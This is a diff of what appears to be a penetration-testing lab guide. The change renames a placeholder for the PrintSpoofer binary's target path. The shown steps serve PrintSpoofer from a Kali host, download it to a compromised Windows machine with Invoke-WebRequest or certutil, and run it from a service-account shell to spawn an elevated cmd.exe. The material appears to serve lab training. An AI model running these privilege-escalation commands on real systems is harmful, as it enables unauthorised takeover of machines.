@@ -1810,7 +1810,7 @@ Fill these blanks before downloading anything:
 | `<KALI_IP>` | The VPN address assigned to Kali, usually the IPv4 address on `tun0`. |
 | `<HTTP_PORT>` | One unused Kali TCP port allowed by the current lab, such as `8000`. |
 | `<PRINTSPOOFER_FILE>` | `PrintSpoofer64.exe` for a 64-bit OS or `PrintSpoofer32.exe` for a 32-bit OS. |
-| `<PRINTSPOOFER>` | One exact writable target destination ending in that filename, such as `C:\Windows\Temp\PrintSpoofer64.exe`. |
+| `<PRINTSPOOFER_PATH>` | The full Windows filesystem path where the binary will be stored on the target, including drive, directories and filename, such as `C:\Windows\Temp\PrintSpoofer64.exe`. |
 
 The helper is not built into Kali or Windows. On Kali, create a dedicated
 directory and download exactly one official v1.0 release matching the target OS.
@@ -1839,10 +1839,12 @@ python3 -m http.server <HTTP_PORT> --bind <KALI_IP>
 ```
 
 From a PowerShell target shell, download the chosen filename into the exact
-`<PRINTSPOOFER>` destination and print its received hash:
+`<PRINTSPOOFER_PATH>` destination and print its received hash. The `$tool`
+variable below stores that Windows filesystem path; it is not a URL or command
+name:
 
 ```powershell
-$tool = '<PRINTSPOOFER>'
+$tool = '<PRINTSPOOFER_PATH>'
 Invoke-WebRequest -UseBasicParsing -Uri 'http://<KALI_IP>:<HTTP_PORT>/<PRINTSPOOFER_FILE>' -OutFile $tool
 (Get-FileHash -LiteralPath $tool -Algorithm SHA256).Hash
 ```
@@ -1850,8 +1852,8 @@ Invoke-WebRequest -UseBasicParsing -Uri 'http://<KALI_IP>:<HTTP_PORT>/<PRINTSPOO
 From a CMD target shell:
 
 ```cmd
-%SystemRoot%\System32\certutil.exe -urlcache -split -f "http://<KALI_IP>:<HTTP_PORT>/<PRINTSPOOFER_FILE>" "<PRINTSPOOFER>"
-%SystemRoot%\System32\certutil.exe -hashfile "<PRINTSPOOFER>" SHA256
+%SystemRoot%\System32\certutil.exe -urlcache -split -f "http://<KALI_IP>:<HTTP_PORT>/<PRINTSPOOFER_FILE>" "<PRINTSPOOFER_PATH>"
+%SystemRoot%\System32\certutil.exe -hashfile "<PRINTSPOOFER_PATH>" SHA256
 ```
 
 Do not execute the target copy unless its SHA-256 exactly matches the Kali
@@ -1859,15 +1861,15 @@ value. Run the matching command from the current recovered service-account
 shell:
 
 ```powershell
-& '<PRINTSPOOFER>' -i -c cmd.exe
+& '<PRINTSPOOFER_PATH>' -i -c cmd.exe
 ```
 
 ```cmd
-"<PRINTSPOOFER>" -i -c cmd.exe
+"<PRINTSPOOFER_PATH>" -i -c cmd.exe
 ```
 
-In the child, run `hostname` and `whoami /all`. Remove `<PRINTSPOOFER>` only if
-you staged it.
+In the child, run `hostname` and `whoami /all`. Remove
+`<PRINTSPOOFER_PATH>` only if you staged it.
 
 | Result | Next |
 | --- | --- |
